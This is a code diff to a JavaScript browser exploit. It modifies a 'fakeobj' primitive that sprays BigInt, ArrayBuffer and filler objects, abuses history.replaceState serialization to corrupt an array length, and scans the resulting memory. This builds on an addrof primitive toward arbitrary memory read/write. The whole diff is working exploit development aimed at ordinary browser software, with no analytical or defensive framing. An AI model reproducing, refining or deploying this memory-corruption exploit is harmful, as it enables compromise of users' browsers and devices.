@@ -421,14 +421,16 @@ var arw = {
     if (test_addrs[0].eq(0)) throw new Error('addrof returned null !!');
     logger.info('addrof works !!');
 
-    // === SSV-BASED FAKEOBJ (BigInt trigger, minimal memory, butterfly scan) ===
+    // === SSV-BASED FAKEOBJ (BigInt + fillers required, butterfly scan) ===
     function fakeobj(addr) {
-      logger.debug('fakeobj: building BigInt SSV (minimal spray)...');
+      logger.debug('fakeobj: building SSV graph...');
       var crafted = new Array(0x10000);
       var spray = new Array(crafted.length - 3);
-      spray[0] = BigInt(1);
-      spray[1] = new ArrayBuffer(0x100000);
-      spray[2] = new ArrayBuffer(0x100000);
+      var i = 0;
+      spray[i++] = BigInt(1);
+      spray[i++] = new ArrayBuffer(0x100000);
+      spray[i++] = new ArrayBuffer(0x100000);
+      for (; i < spray.length; i++) spray[i] = {};
       crafted[0] = spray;
       crafted[1] = {};
       crafted[2] = crafted;
@@ -443,7 +445,7 @@ var arw = {
       v2.set(v1);
       v1 = null; v2 = null;
 
-      logger.debug('fakeobj: calling history.replaceState...');
+      logger.debug('fakeobj: replaceState (' + spray.length + ' spray elements)...');
       history.replaceState(crafted, '');
 
       var corrupted;
@@ -459,10 +461,11 @@ var arw = {
 
       if (len <= 0x10000) {
         history.replaceState(null, '');
+        for (i = 0; i < spray.length; i++) spray[i] = null;
         throw new Error('fakeobj: length not corrupted (' + len + ')');
       }
 
-      logger.info('fakeobj: length corrupted to ' + len + '! Scanning butterfly...');
+      logger.info('fakeobj: length corrupted to ' + len + '! Scanning...');
 
       var fake = null;
       var scanEnd = Math.min(len, 0x10000 + 500);
@@ -477,21 +480,8 @@ var arw = {
         } catch (e) {}
       }
 
-      if (fake === null) {
-        for (idx = 2; idx < scanEnd; idx += 8) {
-          try {
-            var val2 = corrupted[idx];
-            if (val2 !== undefined && val2 !== null && typeof val2 === 'object') {
-              fake = val2;
-              logger.debug('fakeobj: found object at index ' + idx + ' (wide scan)');
-              break;
-            }
-          } catch (e) {}
-        }
-      }
-
       history.replaceState(null, '');
-      spray[1] = null; spray[2] = null;
+      for (i = 0; i < spray.length; i++) spray[i] = null;
       spray.length = 0; crafted[0] = null;
 
       if (fake === null) {
